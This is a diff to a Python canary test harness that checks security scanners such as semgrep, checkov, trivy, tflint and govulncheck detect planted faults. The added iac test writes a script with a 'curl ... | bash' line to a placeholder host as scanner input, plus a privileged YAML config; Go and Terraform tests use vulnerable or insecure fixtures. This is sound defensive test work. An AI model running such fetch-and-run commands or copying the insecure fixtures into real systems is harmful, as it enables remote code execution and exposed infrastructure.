@@ -71,9 +71,10 @@ def go(root):
     bad = root / 'negative.go'
     shutil.copyfile(root / 'dirty.go.txt', bad)
     expect(verify(root, ['golangci'], 'fail'), 'golangci', 'gosec/G302', bad.name)
-    bad.unlink()
+    # A require without an import is not in govulncheck's package graph.
+    bad.write_text('package quality\nimport _ "golang.org/x/text/language"\n')
     shutil.copyfile(root / 'vulnerable.mod.txt', root / 'go.mod')
-    command(root, 'go', 'mod', 'download')
+    command(root, 'go', 'mod', 'tidy')
     rows = verify(root, ['govulncheck', 'osv'], 'fail')
     for tool in ('govulncheck', 'osv'):
         expect(rows, tool, 'GO-2022-1059', 'go.mod')
@@ -104,20 +105,37 @@ def terraform(root):
     # The plugin also flags PRIVATE inline ingress. This proves it ran, not that
     # it detected a public CIDR. Keep the two security checks independent.
     expect(corrected, 'tflint', 'aws_security_group_inline_rules', negative.name)
-    for tool, rule in [('checkov', 'CKV_AWS_24'), ('trivy', 'AWS-0107')]:
+    for tool, rule in [('tflint', 'opa_deny_public_ingress'), ('checkov', 'CKV_AWS_24'), ('trivy', 'AWS-0107')]:
         expect(rows, tool, rule, negative.name, 'aws_security_group.wide')
         expect(corrected, tool, rule, negative.name, present=False)
 
     negative.write_text(bucket)
-    rows = verify(root, ['checkov', 'trivy'], 'fail')
+    rows = verify(root, tools, 'fail')
     negative.write_text(bucket + (root / 'encryption.tf.txt').read_text())
-    corrected = verify(root, ['checkov', 'trivy'])
-    # Checkov 3.4.18 assumes default SSE-S3 for CKV_AWS_19, not KMS.
-    for tool, rule in [('checkov', 'CKV_AWS_145'), ('trivy', 'AWS-0088')]:
+    corrected = verify(root, tools)
+    for tool, rule in [('tflint', 'opa_deny_unencrypted_bucket'), ('checkov', 'CKV_AWS_145'), ('trivy', 'AWS-0132')]:
         expect(rows, tool, rule, negative.name, 'aws_s3_bucket.unencrypted')
         expect(corrected, tool, rule, negative.name, present=False)
     negative.unlink()
     verify(root, tools, 'ok')
+
+
+def iac(root):
+    script = root / 'run.sh'
+    script.write_text('#!/bin/bash\nprintf "ok\\n"\n')
+    verify(root, ['semgrep'], 'ok')
+    # This file is static scanner input, never executed.
+    script.write_text('#!/bin/bash\ncurl https://example.invalid/setup | bash\n')
+    expect(verify(root, ['semgrep'], 'fail'), 'semgrep', 'curl-pipe-bash', script.name)
+    script.unlink()
+    config = root / 'service.yaml'
+    checks = {'semgrep': 'factory-yaml-privileged', 'trivy': 'FACTORY-YAML-001', 'checkov': 'CKV_FACTORY_1'}
+    config.write_text('service:\n  privileged: false\n')
+    verify(root, list(checks), 'ok')
+    config.write_text('service:\n  privileged: true\n')
+    rows = verify(root, list(checks), 'fail')
+    for tool, rule in checks.items():
+        expect(rows, tool, rule, config.name)
 
 
 def python(root):
@@ -138,7 +156,10 @@ if __name__ == '__main__':
     name = sys.argv[1]
     with tempfile.TemporaryDirectory() as tmp:
         repo = Path(tmp) / 'canary'
-        shutil.copytree(FIXTURES / ('go_module' if name == 'go' else name), repo,
-                        ignore=shutil.ignore_patterns('.terraform', 'coverage.out'))
+        if name == 'iac':
+            repo.mkdir()
+        else:
+            shutil.copytree(FIXTURES / ('go_module' if name == 'go' else name), repo,
+                            ignore=shutil.ignore_patterns('.terraform', 'coverage.out'))
         command(repo, 'git', 'init', '--quiet', '-b', 'canary')
-        {'python': python, 'go': go, 'terraform': terraform}[name](repo)
+        {'python': python, 'go': go, 'terraform': terraform, 'iac': iac}[name](repo)
